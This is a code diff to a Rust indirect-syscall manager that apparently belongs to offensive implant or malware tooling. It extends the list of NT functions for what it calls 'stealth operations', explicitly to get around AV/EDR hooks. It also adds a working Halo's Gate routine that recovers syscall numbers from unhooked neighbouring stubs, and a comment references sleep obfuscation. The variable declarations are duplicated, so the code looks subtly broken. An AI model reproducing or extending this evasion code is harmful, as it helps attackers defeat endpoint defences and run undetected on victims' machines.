@@ -96,18 +96,33 @@ impl IndirectSyscallManager {
             debug!("[Syscalls] ntdll base: 0x{:X}", self.ntdll_base);
         }
 
-        // Resolve common NT functions
+        // Resolve all NT functions used in stealth operations.
+        // These are the exact functions AV/EDR hooks — we need indirect access to all of them.
         let functions = [
+            // Memory operations
             "NtAllocateVirtualMemory",
             "NtWriteVirtualMemory",
             "NtProtectVirtualMemory",
+            "NtFreeVirtualMemory",
+            "NtReadVirtualMemory",
+            "NtMapViewOfSection",
+            "NtUnmapViewOfSection",
+            // Thread / process
             "NtCreateThreadEx",
             "NtOpenProcess",
+            "NtOpenThread",
+            "NtTerminateProcess",
+            "NtSuspendThread",
+            "NtResumeThread",
+            "NtGetContextThread",
+            "NtSetContextThread",   // Required for sleep obfuscation APC-stack pivot
+            // Misc
             "NtClose",
             "NtWaitForSingleObject",
-            "NtFreeVirtualMemory",
             "NtQuerySystemInformation",
             "NtDelayExecution",
+            "NtQueryInformationProcess",
+            "NtCreateSection",
         ];
 
         for func in functions.iter() {
@@ -161,24 +176,55 @@ impl IndirectSyscallManager {
             
             let ssn: u16;
             let syscall_addr: usize;
+            let mut ssn = 0u16;
+            let mut syscall_addr = 0usize;
 
             if !is_hooked {
-                // Normal stub - extract SSN from mov eax instruction
-                // bytes[3] = 0xB8 (mov eax)
-                // bytes[4..6] = SSN (little endian)
+                // Normal stub — extract SSN from: mov eax, <SSN>
                 if bytes[3] == 0xB8 {
                     ssn = u16::from_le_bytes([bytes[4], bytes[5]]);
-                    
-                    // Find syscall instruction (0x0F 0x05)
                     syscall_addr = Self::find_syscall_instruction(func_addr as usize)?;
                 } else {
                     return Err("Unexpected instruction pattern".to_string());
                 }
             } else {
-                // Function is hooked - try to recover SSN from neighboring functions
-                // or use hardcoded values
-                return Err(format!("{} is hooked by EDR", function_name));
-            }
+                // ── HALO'S GATE: hooked stub — recover SSN from neighbors ────────
+                // EDR overwrites the first few bytes with a JMP. We scan adjacent
+                // stubs (which may not be hooked) and infer this SSN by ±offset.
+                // SSNs are contiguous in the EAT sort order, so neighbor±n = our SSN±n.
+                let mut found = false;
+                let stub_size: usize = 32; // average Nt stub size
+
+                'outer: for delta in 1usize..=20 {
+                    for sign in [1isize, -1isize] {
+                        let neighbor_addr = (func_addr as isize)
+                            .saturating_add((delta as isize) * (stub_size as isize) * sign) as usize;
+                        let neighbor_bytes = std::slice::from_raw_parts(neighbor_addr as *const u8, 8);
+
+                        // Check if neighbor stub is clean (not hooked)
+                        if neighbor_bytes[0] == 0x4C  // mov r10, rcx
+                            && neighbor_bytes[1] == 0x8B
+                            && neighbor_bytes[2] == 0xD1
+                            && neighbor_bytes[3] == 0xB8  // mov eax, SSN
+                        {
+                            let neighbor_ssn = u16::from_le_bytes([neighbor_bytes[4], neighbor_bytes[5]]);
+                            // Our SSN = neighbor_ssn ∓ delta (opposite sign from direction)
+                            let our_ssn = (neighbor_ssn as isize - (delta as isize * sign)) as u16;
+                            // Find syscall gadget inside neighbor (clean) stub
+                            if let Ok(sc_addr) = Self::find_syscall_instruction(neighbor_addr) {
+                                ssn = our_ssn;
+                                syscall_addr = sc_addr;
+                                found = true;
+                                break 'outer;
+                            }
+                        }
+                    }
+                }
+                if !found {
+                    return Err(format!("{} is hooked and Halo's Gate recovery failed", function_name));
+                }
+                // ssn and syscall_addr are now set via Halo's Gate recovery
+            } // end else (hooked)
 
             Ok(SyscallInfo {
                 ssn,
@@ -186,7 +232,7 @@ impl IndirectSyscallManager {
                 name: function_name.to_string(),
                 is_hooked,
             })
-        }
+        } // end unsafe
     }
 
     /// Find the syscall instruction (0x0F 0x05) in the function
